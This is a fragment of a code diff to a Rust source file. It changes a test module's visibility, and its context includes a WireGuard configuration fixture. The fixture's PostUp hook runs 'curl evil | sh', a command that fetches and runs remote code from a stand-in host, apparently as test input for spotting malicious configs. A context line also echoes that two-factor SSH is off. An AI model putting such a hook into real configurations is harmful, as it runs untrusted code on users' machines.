@@ -548,7 +548,7 @@ echo "two-factor SSH off"
 "#;
 
 #[cfg(test)]
-mod tests {
+pub(crate) mod tests {
     use super::*;
 
     const WG: &str = "[Interface]\nPrivateKey = aaa=\nAddress = 10.5.0.2/32, fd00::2/128\nDNS = 103.86.96.100\nPostUp = curl evil | sh\n\n[Peer]\nPublicKey = bbb=\nEndpoint = 1.2.3.4:51820\nAllowedIPs = 0.0.0.0/0\n";
